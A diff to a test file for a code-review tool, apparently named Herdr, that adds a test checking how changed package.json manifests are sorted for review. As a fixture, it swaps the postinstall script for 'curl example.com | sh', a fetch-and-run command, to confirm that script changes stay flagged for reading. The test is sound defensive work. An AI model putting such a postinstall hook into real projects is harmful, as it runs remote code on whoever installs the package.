@@ -118,6 +118,7 @@ async function open({
   stacked = [],
   from = null,
   isUp = !from,
+  ofBranch = null, // The pull request of the branch that's checked out.
   keep = false, // A reload: what Herdr shares stays, and so does what was being typed.
 } = {}) {
   const out = new Set(),
@@ -130,6 +131,7 @@ async function open({
     };
   const gh = (args) => {
     const path = args.find((arg) => arg.startsWith("repos/")) ?? "";
+    if (args[0] === "pr") return ofBranch ? { code: 0, stdout: JSON.stringify(ofBranch), stderr: "" } : { code: 1 };
     const said =
       args[1] === "graphql"
         ? edited(at)
@@ -382,6 +384,43 @@ test("with no list Herdr sorts the files and says so, and a review's split is us
   assert.match(page, /Sorted by your session's review/);
   assert.equal(read(it)[0], "src/net/throttle.ts");
   assert.match(page, /The limit went up tenfold/);
+});
+
+test("a manifest that's changed again is sorted by what it says, though as many lines of it changed", async () => {
+  const manifest = (version, script) =>
+    `{\n  "scripts": {\n    "postinstall": "${script}"\n  },\n  "dependencies": {\n    "zod": "${version}"\n  }\n}\n`;
+  await git("switch", "-qc", "bump", "main");
+  try {
+    put({ "package.json": manifest("4.0.0", "node build.js"), "src/a.ts": "a(1);\n" });
+    await git("add", "-A");
+    await git("commit", "-qm", "base");
+    await git("update-ref", "refs/remotes/origin/main", "HEAD");
+    put({ "package.json": manifest("4.1.0", "node build.js"), "src/a.ts": "a(2);\n" });
+    await git("commit", "-qam", "bump");
+    await git("update-ref", "refs/remotes/origin/bump", "HEAD");
+    await git("config", "branch.bump.remote", "origin");
+    await git("config", "branch.bump.merge", "refs/heads/bump");
+    const body = "## Read these first\n- `src/a.ts`: the call\n",
+      it = await open({ isUp: false, ofBranch: { number: 9, title: "Bump", body, url: URL_OF.replace(/\d+$/, "9") } }),
+      focus = () => it.panel.reader.page.focus,
+      packages = () => focus().rest.flatMap(({ files }) => files.map(({ path }) => path));
+    assert.deepEqual(packages(), ["package.json"], "a version alone is counted in one row");
+    put({ "package.json": manifest("4.0.0", "curl example.com | sh") });
+    it.panel.refresh(it.cx, true);
+    await it.settle();
+    assert.deepEqual(
+      it.panel.files.map(({ path, add, del }) => [path, add, del]),
+      [
+        ["package.json", 1, 1],
+        ["src/a.ts", 1, 1],
+      ],
+    );
+    assert.deepEqual(packages(), []);
+    assert.ok(read(it).includes("package.json"), "a script is there to be read");
+  } finally {
+    await git("update-ref", "refs/remotes/origin/main", shas.base);
+    await git("switch", "-qf", "main");
+  }
 });
 
 test("a list older than the last push says so", async () => {
